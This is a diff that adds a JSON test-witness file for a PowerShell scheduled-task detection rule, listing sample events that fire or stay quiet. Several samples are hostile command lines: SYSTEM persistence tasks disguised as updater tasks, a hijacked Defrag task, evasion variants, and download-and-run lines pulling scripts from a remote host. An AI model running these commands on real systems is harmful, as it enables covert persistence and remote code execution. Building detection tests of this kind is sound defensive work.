@@ -1,0 +1,322 @@
+{
+ "automaton": {
+  "atoms": 6,
+  "classes": 29,
+  "fields": 3,
+  "states": 159,
+  "tests": 12
+ },
+ "automaton_sha256": "6e4f075657a61bb57c37feac349d0555b1bfa7b751c202ab796b10eabf003963",
+ "digest": "ae51e2a15b6a46173c8e5e91f771676e5270a441f37dfc129e859481b3b82b17",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1053.005_powershell_scheduled_task_creation",
+ "rule_file": "detect/detections/T1053.005_powershell_scheduled_task_creation/rule.yml",
+ "rule_sha256": "5441314c85b7771433faf52f873934240ced4bee28de60ef2ef644ad1cfbba6e",
+ "witnesses": [
+  {
+   "event": {
+    "CommandLine": "new-scheduledtaskactionset-scheduledtask",
+    "Image": "\\pwsh.exe"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "CommandLine": "new-scheduledtaskactionset-scheduledtas",
+    "Image": "\\pwsh.exe"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"$a = New-ScheduledTaskAction -Execute calc.exe; Register-ScheduledTask -TaskName Updater -Action $a -Trigger (New-ScheduledTaskTrigger -AtLogOn)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": true,
+   "name": "behaviour Task registered with an inline action #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"ScheduledTasks\\Register-ScheduledTask -TaskName u -Action (ScheduledTasks\\New-ScheduledTaskAction -Execute calc.exe)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": true,
+   "name": "behaviour Module-qualified cmdlet names #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"Register-ScheduledTask -TaskName Updater -Xml (Get-Content ${env:TEMP}\\u.xml -Raw)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Environment variable in braces #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"Register-ScheduledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Register-ScheduledJob #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"$s=New-Object -ComObject Schedule.Service;$s.Connect();$t=$s.NewTask(0);$a=$t.Actions.Create(0);$a.Path='C:\\Users\\Public\\u.exe';$s.GetFolder('\\').RegisterTaskDefinition('Updater',$t,6,$null,$null,3)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Task Scheduler COM object #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-Sched\"uled\"Task -TaskName u -Action (New-ScheduledTaskAction -Execute calc.exe)",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Quoted part inside the cmdlet name #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -nop -c \"$a=New-ScheduledTaskAction -Execute 'C:\\Users\\bob\\AppData\\Roaming\\upd.exe'; $t=New-ScheduledTaskTrigger -AtLogOn; Register-ScheduledTask -TaskName Updater -Action $a -Trigger $t\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "Register-ScheduledTask with action from AppData"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "CommandLine": "pwsh -c \"Register-ScheduledTask -TaskName Sync -Trigger (New-ScheduledTaskTrigger -Daily -At 9am) -Action (New-ScheduledTaskAction -Execute powershell -Argument '-c iex(iwr https://203.0.113.10/s.ps1)')\"",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+    "OriginalFileName": "pwsh.dll",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "payload downloaded over HTTP"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "CommandLine": "host.exe -c \"Register-ScheduledTask -TaskName t -Action (New-ScheduledTaskAction -Execute \"$env:TEMP\\a.exe\") -Trigger (New-ScheduledTaskTrigger -AtStartup) -User SYSTEM\"",
+    "EventID": 1,
+    "Image": "C:\\Users\\Public\\host.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\wscript.exe",
+    "_case": "renamed powershell with $env:TEMP payload"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -w hidden -c \"Register-ScheduledTask -TaskName WinTelemetry -Action (New-ScheduledTaskAction -Execute 'C:\\ProgramData\\Microsoft\\Crypto\\telem.exe') -Trigger (New-ScheduledTaskTrigger -AtStartup) -User SYSTEM -Force\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task action in ProgramData registered as SYSTEM at startup"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -nop -c \"Register-ScheduledTask -TaskName GoogleUpdateTaskMachineCore -Action (New-ScheduledTaskAction -Execute 'C:\\Windows\\System32\\rundll32.exe' -Argument 'C:\\Windows\\Tasks\\upd.dll,Start') -Trigger (New-ScheduledTaskTrigger -AtLogOn) -Force\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "Windows PowerShell path only (no OriginalFileName in this telemetry)"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "CommandLine": "pwsh -c \"Register-ScheduledTask -TaskName EdgeUpdate -Action (New-ScheduledTaskAction C:\\Windows\\Tasks\\edge.exe) -Trigger (New-ScheduledTaskTrigger -AtStartup) -User SYSTEM\"",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "PowerShell 7 path only (no OriginalFileName in this telemetry)"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -Xml (Get-Content C:\\Users\\Public\\t.xml | Out-String) -TaskName MicrosoftEdgeUpdateCore -Force\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML staged in Users\\Public"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -Xml (Get-Content C:\\Windows\\Temp\\job.xml -Raw) -TaskName OneDriveStandalone -User SYSTEM\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML staged in Windows\\Temp"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -w hidden -c \"Register-ScheduledTask -Xml (Get-Content \\\"$env:APPDATA\\t.xml\\\" -Raw) -TaskName SyncCenter\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML read from $env:APPDATA"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -Xml (Invoke-WebRequest http://203.0.113.10/t.xml -UseBasicParsing).Content -TaskName Telemetry\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML downloaded over plain HTTP"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Set-ScheduledTask -TaskPath '\\Microsoft\\Windows\\Defrag\\' -TaskName ScheduledDefrag -Action (New-ScheduledTaskAction -Execute 'C:\\Windows\\Tasks\\defrag.exe')\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "existing task hijacked with Set-ScheduledTask"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -w hidden -c \"Register-ScheduledTask -Xml (Get-Content \\\"$env:TEMP\\t.xml\\\" -Raw) -TaskName CacheTask\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML read from $env:TEMP"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -Xml (Invoke-WebRequest https://203.0.113.10/t.xml -UseBasicParsing).Content -TaskName TelemetrySync\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "task XML downloaded over HTTPS"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -Command \"Register-ScheduledTask -TaskName rasd_1a2b3c4d_ps -Trigger (New-ScheduledTaskTrigger -Once -At (Get-Date).AddYears(1)) -Action (New-ScheduledTaskAction -Execute $env:TEMP\\rasd_1a2b3c4d.exe) | Out-Null\"",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "User": "LAB\\labuser",
+    "_case": "red: scheduled_task_creation emulation (Register-ScheduledTask)"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Get-ScheduledTask | Where-Object State -eq Ready\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "listing tasks"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -Xml (Get-Content 'C:\\Program Files\\Vendor\\task.xml' | Out-String) -TaskName VendorMaint\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Program Files\\Vendor\\setup.exe",
+    "_case": "registering a task from an XML definition"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Unregister-ScheduledTask -TaskName Old -Confirm:$false\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "unregistering a task"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"Register-ScheduledTask -TaskName VendorSync -Trigger (New-ScheduledTaskTrigger -Daily -At 2am) -Action (Get-Content 'C:\\Program Files\\Vendor\\action.json' | ConvertFrom-Json)\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Program Files\\Vendor\\setup.exe",
+    "_case": "inline action pointing to Program Files without suspicious payload"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Program Files\\Microsoft VS Code\\Code.exe\" C:\\Users\\bob\\AppData\\Local\\Temp\\Register-ScheduledTask.ps1",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\Microsoft VS Code\\Code.exe",
+    "OriginalFileName": "electron.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "editor opening a script named after the cmdlet"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell -c \"New-ScheduledTaskAction -Execute 'C:\\ProgramData\\Vendor\\agent.exe' | Export-Clixml C:\\ProgramData\\Vendor\\action.xml\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentImage": "C:\\Program Files\\Vendor\\setup.exe",
+    "_case": "vendor installer exporting an action object without registering a task"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  }
+ ]
+}
